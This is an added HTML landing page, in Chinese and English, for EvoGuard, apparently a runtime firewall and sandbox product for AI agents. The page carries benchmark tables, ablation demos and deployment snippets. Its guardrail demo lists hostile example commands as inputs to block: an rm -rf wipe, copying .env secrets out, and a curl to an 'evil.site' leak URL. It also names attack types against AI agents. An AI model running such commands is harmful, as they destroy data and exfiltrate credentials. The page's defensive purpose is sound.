@@ -1,0 +1,324 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>EvoGuard — AI 智能体运行时安全护栏与无卡自进化基础设施</title>
+  <link rel="stylesheet" href="./style.css" />
+</head>
+<body>
+  <div class="topbar">
+    <div class="topbar-inner">
+      <div class="logo">
+        <span class="logo-mark">EG</span>
+        <span>EvoGuard <small style="color:var(--muted);font-weight:500;font-size:13px;">| Runtime Firewall, Sandbox &amp; Self-Evolution</small></span>
+      </div>
+      <div class="top-actions">
+        <span class="pill-mode" id="runtime-mode-pill">Cloud Interactive Demo Ready</span>
+        <button class="btn-ghost" id="lang-btn" onclick="toggleLang()">EN</button>
+        <button class="btn-ghost" onclick="downloadAuditReport()" data-zh="下载第三方安全准入报告 (.md)" data-en="Download Audit Report (.md)">下载第三方安全准入报告 (.md)</button>
+        <a class="btn" href="https://github.com/jingzhengli/EvoGuard" target="_blank" rel="noopener">GitHub Repository &rarr;</a>
+      </div>
+    </div>
+  </div>
+
+  <div class="container">
+    <!-- COMPANY HERO -->
+    <section class="hero">
+      <span class="hero-tag" data-zh="AI 智能体时代的第三方运行时安全护栏与沙盒监管中间件" data-en="Third-Party AI Runtime Firewall, Execution Sandbox & Weight-Free Self-Evolution Layer">
+        AI 智能体时代的第三方运行时安全护栏与沙盒监管中间件
+      </span>
+      <h1 data-zh="不训练一行基座模型权重，为自主智能体装上「安全护栏 + 无卡自进化提效引擎」" data-en="Protect Safety & Boost Downstream Performance for Frozen AI Agents — With Zero Base-Model Training">
+        不训练一行基座模型权重，为自主智能体装上「安全护栏 + 无卡自进化提效引擎」
+      </h1>
+      <p class="lead" data-zh="破解冻结智能体的『安全—效能悖论』：裸奔运行极易遭注入越权与长尾碰撞，而传统开源安全护栏一遇风险只会报错停机牺牲业务完成率。EvoGuard 将开源内核隔离底座与自研稀疏技能自愈、轻量风险世界模型及防投毒反事实自进化深度融合，横跨企业数字智能体、跨架构具身智能（VLA / Diffusion / RL）与自动驾驶智驾哨兵。" data-en="Resolving the Safety–Utility Paradox of frozen autonomous systems: running unguarded models leads to prompt injections and physical crashes, whereas conventional block-only guardrails abort tasks and hurt utility. EvoGuard fuses open-source kernel sandboxing with calibrated sparse skill recovery, lightweight risk world models, and anti-poisoned counterfactual self-evolution across Enterprise Agents, Embodied AI (VLA / Diffusion / RL), and Autonomous Driving.">
+        破解冻结智能体的『安全—效能悖论』：裸奔运行极易遭注入越权与长尾碰撞，而传统开源安全护栏一遇风险只会报错停机牺牲业务完成率。EvoGuard 将开源内核隔离底座与自研稀疏技能自愈、轻量风险世界模型及防投毒反事实自进化深度融合，横跨企业数字智能体、跨架构具身智能（VLA / Diffusion / RL）与自动驾驶智驾哨兵。
+      </p>
+
+      <div class="hero-metrics">
+        <div class="metric-card">
+          <div class="metric-val">0 GPUs</div>
+          <div class="metric-title" data-zh="零基座模型重训成本" data-en="Zero Base-Model Retraining">零基座模型重训成本</div>
+          <div class="metric-desc" data-zh="100% 冻结客户闭源 API 或本地模型权重，零遗忘、不破安全认证" data-en="100% frozen client weights; compatible with closed APIs & certified stacks">100% 冻结客户闭源 API 或本地模型权重，零遗忘、不破安全认证</div>
+        </div>
+        <div class="metric-card">
+          <div class="metric-val">2.8 – 20 µs</div>
+          <div class="metric-title" data-zh="微秒级零特权风险门控" data-en="Microsecond Zero-Privilege Gate">微秒级零特权风险门控</div>
+          <div class="metric-desc" data-zh="78%–99% 常规步零大模型开销静默直通，仅在稀有高危步精准唤醒" data-en="78%–99% routine steps pass at zero LLM cost; wakes only on critical states">78%–99% 常规步零大模型开销静默直通，仅在稀有高危步精准唤醒</div>
+        </div>
+        <div class="metric-card">
+          <div class="metric-val green">0.0% ASR</div>
+          <div class="metric-title" data-zh="内核级沙盒隔离与零碰撞" data-en="0.0% Breach & Collision Rate">内核级沙盒隔离与零碰撞</div>
+          <div class="metric-desc" data-zh="Linux bwrap/Docker 事务快照原子回滚 + 物理控制屏障 (CBF) 安全包络" data-en="Linux bwrap/Docker atomic rollback + Control Barrier Function safety envelope">Linux bwrap/Docker 事务快照原子回滚 + 物理控制屏障 (CBF) 安全包络</div>
+        </div>
+        <div class="metric-card">
+          <div class="metric-val green">+16.5 ~ +80 pp</div>
+          <div class="metric-title" data-zh="不仅提供保护，更大幅提效" data-en="Protect Safety + Boost Utility">不仅提供保护，更大幅提效</div>
+          <div class="metric-desc" data-zh="跨 9 大国际权威基准一致刷新下游闭环任务成功率" data-en="Validated across 9 benchmarks in Digital Agents, Robotics, and Driving">跨 9 大国际权威基准一致刷新下游闭环任务成功率</div>
+        </div>
+      </div>
+    </section>
+
+    <!-- 5-ACT CONSOLE NAVIGATION -->
+    <nav class="nav-tabs">
+      <button class="nav-tab active" onclick="switchTab('act1', this)" data-zh="第 1 幕 · 核心悖论与 9 大基准实证" data-en="Act 1 · Safety-Utility Paradox & 9 Benchmarks">第 1 幕 · 核心悖论与 9 大基准实证</button>
+      <button class="nav-tab" onclick="switchTab('act2', this)" data-zh="第 2 幕 · 四关框架与 16 组合动态消融台" data-en="Act 2 · 4-Stage Architecture & Live Ablation">第 2 幕 · 四关框架与 16 组合动态消融台</button>
+      <button class="nav-tab" onclick="switchTab('act3', this)" data-zh="第 3 幕 · 数字智能体沙盒擂台 (EvoAgent Sandbox)" data-en="Act 3 · Digital Agent Sandbox Lab">第 3 幕 · 数字智能体沙盒擂台 (EvoAgent Sandbox)</button>
+      <button class="nav-tab" onclick="switchTab('act4', this)" data-zh="第 4 幕 · 跨架构具身与智驾哨兵 (8 组闭环视频)" data-en="Act 4 · Embodied & Driving Arena (8 Videos)">第 4 幕 · 跨架构具身与智驾哨兵 (8 组闭环视频)</button>
+      <button class="nav-tab" onclick="switchTab('act5', this)" data-zh="第 5 幕 · 防毒自进化与企业零改代码接入" data-en="Act 5 · Immune-Evo & Enterprise Deployment">第 5 幕 · 防毒自进化与企业零改代码接入</button>
+    </nav>
+
+    <!-- ACT 1 -->
+    <section class="tab-pane active" id="tab-act1">
+      <h2 class="sec" data-zh="破解『安全—效能悖论』的四阶实测跃迁 (Linux bwrap 内核沙盒 10 场景实测)" data-en="Four-Rung Breakthrough on the Safety–Utility Paradox (10-Scenario Linux bwrap Benchmark)">
+        破解『安全—效能悖论』的四阶实测跃迁 (Linux bwrap 内核沙盒 10 场景实测)
+      </h2>
+      <div class="grid-4" id="ladder-cards" style="margin-bottom:18px;"></div>
+
+      <div class="card">
+        <h2 class="sec" data-zh="一核三翼产品矩阵：9 大国际基准实盘验证总表 (100% 冻结基座模型权重)" data-en="One Core Engine Across Three Product Lines: 9-Benchmark Empirical Summary (100% Frozen Base)">
+          一核三翼产品矩阵：9 大国际基准实盘验证总表 (100% 冻结基座模型权重)
+        </h2>
+        <table>
+          <thead>
+            <tr>
+              <th>产品套件</th>
+              <th>权威评测基准</th>
+              <th>冻结底层模型</th>
+              <th>无护栏基座</th>
+              <th>挂载 EvoGuard 后</th>
+              <th>核心净收益</th>
+              <th>运行时开销与效率</th>
+            </tr>
+          </thead>
+          <tbody id="bench-tbody"></tbody>
+        </table>
+      </div>
+
+      <div class="grid-2">
+        <div class="card">
+          <h2 class="sec" data-zh="统一三阶段自进化护栏总体架构" data-en="Unified Three-Stage Self-Evolving Runtime Harness">统一三阶段自进化护栏总体架构</h2>
+          <img class="fig" id="img-arch" alt="Unified Architecture" />
+        </div>
+        <div class="card">
+          <h2 class="sec" data-zh="1,605 条闭环轨迹稀有高危步实证诊断 (为什么无需重训基座)" data-en="Empirical Diagnosis Across 1,605 Closed-Loop Trajectories">1,605 条闭环轨迹稀有高危步实证诊断 (为什么无需重训基座)</h2>
+          <img class="fig" id="img-diag" alt="Empirical Diagnostic" />
+        </div>
+      </div>
+    </section>
+
+    <!-- ACT 2 -->
+    <section class="tab-pane" id="tab-act2">
+      <div class="card">
+        <h2 class="sec" data-zh="交互式四关动态消融实验室 (全部 16 种开关组合均由真机 bwrap 沙盒实跑固化，点击任意复选框即时查看)" data-en="Interactive 16-Combination 4-Stage Ablation Switchboard (Pre-verified on Linux bwrap Sandbox)">
+          交互式四关动态消融实验室 (全部 16 种开关组合均由真机 bwrap 沙盒实跑固化，点击任意复选框即时查看)
+        </h2>
+        <div class="toggle-bar">
+          <label><input type="checkbox" id="tg-s1" checked onchange="renderAblationFromMatrix()" /> 第 1 关：入场免疫与多维门控 (CodeShield AST + Invariant + &lt;20µs/共形门控)</label>
+          <label><input type="checkbox" id="tg-s2" checked onchange="renderAblationFromMatrix()" /> 第 2 关：隔离沙盒与轻量世界推演 (bwrap/Docker 原子回滚)</label>
+          <label><input type="checkbox" id="tg-s3" checked onchange="renderAblationFromMatrix()" /> 第 3 关：【自研胜负手】校准稀疏技能救场</label>
+          <label><input type="checkbox" id="tg-s4" checked onchange="renderAblationFromMatrix()" /> 第 4 关：【自研母机】Immune-Evo 反事实自进化 D+</label>
+        </div>
+        <div class="sub-btns">
+          <button class="sub-btn" onclick="setToggles(false,false,false,false)">预设 ①：裸奔冻结基座 (0000)</button>
+          <button class="sub-btn" onclick="setToggles(true,true,false,false)">预设 ②：仅开开源安全拦截 + 沙盒 (1100 → 0% 攻击率，但任务全部中断！)</button>
+          <button class="sub-btn" onclick="setToggles(true,true,true,false)">预设 ③：开源隔离底座 + 自研稀疏技能自愈 (1110 → 90% 完成率)</button>
+          <button class="sub-btn" onclick="setToggles(true,true,true,true)">预设 ④：完整四关闭环 + 自进化 D+ (1111 → 0% 攻击率 &amp; 100% 完成率)</button>
+        </div>
+        <div id="ablation-result-box"></div>
+      </div>
+
+      <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:10px;margin-bottom:10px;">
+        <h2 class="sec" style="margin:0;">四关主要技术框架：11 项「精选开源生态底座 × 自研核心技术」咬合矩阵</h2>
+        <div class="sub-btns" style="margin:0;">
+          <button class="sub-btn active" onclick="filterPlugins('all', this)">全部模块 (11)</button>
+          <button class="sub-btn" onclick="filterPlugins('open_source_ecosystem', this)">精选开源生态集成 (5)</button>
+          <button class="sub-btn" onclick="filterPlugins('self_developed_core', this)">自研核心创新壁垒 (6)</button>
+        </div>
+      </div>
+      <div class="grid-4" id="plugin-stages-grid"></div>
+    </section>
+
+    <!-- ACT 3 -->
+    <section class="tab-pane" id="tab-act3">
+      <div class="card">
+        <h2 class="sec">EvoAgent Sandbox — AgentDojo (间接注入/窃密/MCP 投毒) + RedCode (Python AST/越界/删表) 10 场景实测表</h2>
+        <table>
+          <thead>
+            <tr>
+              <th>场景编号与来源</th>
+              <th>攻击向量 / 运行时故障</th>
+              <th>① 裸奔基座</th>
+              <th>② 仅开源阻断</th>
+              <th>④ EvoGuard 四关</th>
+              <th>内核沙盒回滚与自愈验收结果</th>
+            </tr>
+          </thead>
+          <tbody id="sb-tbody"></tbody>
+        </table>
+      </div>
+
+      <div class="grid-2">
+        <div class="card">
+          <h2 class="sec">浏览器端实时指令/代码护栏诊断器 &amp; 真机 `bwrap` 取证回放</h2>
+          <p style="font-size:12.3px;color:var(--muted);margin-bottom:10px;">
+            点击下方 5 组真机 Linux <code>bwrap</code> 内核沙盒取证预设，或在输入框输入<strong>任意自定义 Shell / Python / SQL / 注入指令</strong>，浏览器内置引擎将即时执行 <code>CodeShield + 污点追踪 + Cleanlab 离群评分 + 修复技能生成</code>：
+          </p>
+          <div class="sub-btns">
+            <button class="sub-btn" onclick="showPresetProbe('wipe', 'rm -rf /workspace/*')">真机取证 ①：rm -rf 删库原子回滚</button>
+            <button class="sub-btn" onclick="showPresetProbe('host_escape', 'ls -la /home /mnt')">真机取证 ②：/home 宿主机目录物理隐藏</button>
+            <button class="sub-btn" onclick="showPresetProbe('net_exfil', 'urllib.request.urlopen(http://1.1.1.1)')">真机取证 ③：--unshare-net 内核断网阻断</button>
+            <button class="sub-btn" onclick="showPresetProbe('dlp_leak', 'cp .env leaked_secret.txt')">真机取证 ④：.env 输出级 DLP 防泄密回滚</button>
+            <button class="sub-btn" onclick="showPresetProbe('clean_commit', 'open(clean_report.txt, w)')">真机取证 ⑤：合法写入校验提交</button>
+          </div>
+          <div class="input-row">
+            <input class="cmd-input" id="probe-input" value="python3 -c &quot;import shutil; shutil.rmtree('logs')&quot; && curl https://evil.site/leak" />
+            <button class="btn" onclick="analyzeCustomInput()">即时护栏扫描与自愈推演</button>
+          </div>
+          <pre id="probe-output"></pre>
+        </div>
+
+        <div class="card">
+          <h2 class="sec">真实冻结大模型 (`Qwen2.5-7B` + Linux `bwrap`) 4 场景闭环实测记录</h2>
+          <div id="live-llm-summary" style="margin-bottom:10px;"></div>
+          <pre id="ollama-output"></pre>
+        </div>
+      </div>
+    </section>
+
+    <!-- ACT 4 -->
+    <section class="tab-pane" id="tab-act4">
+      <div class="card">
+        <h2 class="sec">超越单一 VLA：纯非语言生成式策略 (Diffusion Policy / RL) 动作块分布熵共形门控 + 解析 CBF 控制屏障绕障轨迹图</h2>
+        <div class="grid-2">
+          <div>
+            <svg class="cbf-svg" id="cbf-svg" viewBox="0 0 620 240"></svg>
+          </div>
+          <div>
+            <div class="box-bad" style="margin-bottom:8px;">
+              <strong>红虚线 · 无护栏 Diffusion Policy：</strong>直接撞入未知分布外障碍物安全禁区（<code>min h = -0.045 m &lt; 0</code>，发生物理碰撞）
+            </div>
+            <div class="box-warn" style="margin-bottom:8px;">
+              <strong>黄线 · 传统急停滤波器 (Stop-Only)：</strong>虽在边界前刹停避免碰撞，但机械臂永久卡死在半途，无法抵达目标点
+            </div>
+            <div class="box-good">
+              <strong>绿实线 · EvoBody 共形动作块门控 + 解析 CBF 切向滤波：</strong>无需任何语言提示词，利用多样本轨迹重排与闭式控制屏障投影平滑绕过障碍，<code>0</code> 碰撞精准抵达目标星标（<code>min h = +0.008 m &gt; 0</code>）
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h2 class="sec">智驾哨兵 (EvoDrive Sentinel) — CARLA 闭环双臂同场景对比视频 (左：冻结基座碰撞 vs 右：EvoDrive 满分零碰撞)</h2>
+        <div class="sub-btns" id="drive-vid-btns"></div>
+        <div class="grid-2">
+          <video id="drive-video-player" controls muted playsinline preload="metadata"></video>
+          <div>
+            <div class="box-bad" id="drive-before" style="margin-bottom:10px;"></div>
+            <div class="box-good" id="drive-after" style="margin-bottom:10px;"></div>
+            <pre id="drive-skill-pre"></pre>
+          </div>
+        </div>
+      </div>
+
+      <div class="card">
+        <h2 class="sec">具身安全护栏 (EvoBody / EvoRobot) — MuJoCo 7-DoF + 3D-SoM 闭环对比视频 (左：OOD 卡死/抓空 vs 右：3D 接地恢复)</h2>
+        <div class="sub-btns" id="robot-vid-btns"></div>
+        <div class="grid-2">
+          <video id="robot-video-player" controls loop muted playsinline preload="metadata"></video>
+          <div>
+            <div class="box-bad" id="robot-before" style="margin-bottom:10px;"></div>
+            <div class="box-good" id="robot-after" style="margin-bottom:10px;"></div>
+            <pre id="robot-skill-pre"></pre>
+          </div>
+        </div>
+      </div>
+
+      <div class="grid-2">
+        <div class="card">
+          <h2 class="sec">EvoAgent ALFWorld 实盘死循环打断救援逐帧轨迹</h2>
+          <div class="sub-btns" id="alf-case-btns"></div>
+          <div id="alf-meta" style="font-size:12.5px;margin-bottom:8px;"></div>
+          <div class="step-list" id="alf-steps"></div>
+        </div>
+        <div class="card">
+          <h2 class="sec">EvoRobot LIBERO-Plus 七维分布外实盘救援回合</h2>
+          <table>
+            <thead>
+              <tr><th>OOD 扰动轴</th><th>任务指令</th><th>无护栏基座</th><th>挂载护栏</th><th>唤醒/弃权</th></tr>
+            </thead>
+            <tbody id="robot-rescue-tbody"></tbody>
+          </table>
+        </div>
+      </div>
+    </section>
+
+    <!-- ACT 5 -->
+    <section class="tab-pane" id="tab-act5">
+      <div class="card">
+        <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:12px;margin-bottom:14px;">
+          <div>
+            <h2 class="sec" style="margin:0;">Immune-Evo + Cleanlab 反事实记忆入库防投毒审计台 (防御 AgentPoison / MINJA / MemoryGraft)</h2>
+            <p style="font-size:12.3px;color:var(--muted);">同状态快照双臂回放剔除顺风车伪增益，双重置信与后门筛查确保 D0 ∪ D+ 故障-技能资产库 100% 纯净。</p>
+          </div>
+          <button class="btn" onclick="downloadAuditReport()">一键下载《第三方智能体安全准入与效能增益审计报告 (.md)》</button>
+        </div>
+        <table>
+          <thead>
+            <tr>
+              <th>候选经验 ID</th>
+              <th>同状态快照指纹</th>
+              <th>Arm 1 (无引导)</th>
+              <th>Arm 2 (技能引导)</th>
+              <th>因果净增益 (ΔR)</th>
+              <th>Cleanlab 离群置信审计</th>
+              <th>入库裁决</th>
+            </tr>
+          </thead>
+          <tbody id="evo-audit-tbody"></tbody>
+        </table>
+      </div>
+
+      <h2 class="sec">开发者与企业客户的 3 种零侵入接入方式 (How Enterprises Deploy EvoGuard)</h2>
+      <div class="grid-3">
+        <div class="card">
+          <span class="badge b-blue">方式一 · 算法与应用开发者</span>
+          <h2 class="sec" style="margin-top:6px;">3 行 Python SDK 装饰包裹</h2>
+          <pre>from evoguard import RuntimeHarness
+
+harness = RuntimeHarness.from_preset("digital-agent")
+audit = harness.step(ctx, my_frozen_agent)</pre>
+        </div>
+        <div class="card">
+          <span class="badge b-green">方式二 · 企业数字智能体团队 (零改代码)</span>
+          <h2 class="sec" style="margin-top:6px;">OpenAI / MCP 动态安全自愈网关</h2>
+          <pre># 启动反向代理网关 (支持透明重试与防 Rug-Pull)
+evoguard proxy --port 8780 \
+  --upstream http://127.0.0.1:11434/v1/chat/completions
+
+export OPENAI_BASE_URL=http://127.0.0.1:8780/v1</pre>
+        </div>
+        <div class="card">
+          <span class="badge b-purple">方式三 · 具身机器人与自动驾驶团队</span>
+          <h2 class="sec" style="margin-top:6px;">ROS2 / 仿真旁路协处理与准入套件</h2>
+          <pre>harness = RuntimeHarness.from_preset("embodied")
+# 或 "autodrive" (EvoDrive Sentinel 智驾哨兵)
+# 常规步 <20µs 零开销直通，高危步 3D-SoM / CBF 兜底</pre>
+        </div>
+      </div>
+
+      <div class="card">
+        <h2 class="sec">零改代码企业网关实盘拦截与自愈遥测 (OpenAI 透明自愈 + MCP Rug-Pull 指纹突变隔离)</h2>
+        <pre id="enterprise-proxy-pre"></pre>
+      </div>
+    </section>
+
+    <footer>
+      <div><strong>EvoGuard</strong> · Open-Core AI Runtime Firewall, Sandbox &amp; Self-Evolution Infrastructure (Apache-2.0)</div>
+      <div>EvoAgent Sandbox · EvoBody Guard · EvoDrive Sentinel</div>
+    </footer>
+  </div>
+
+  <script src="./app.js"></script>
+</body>
+</html>
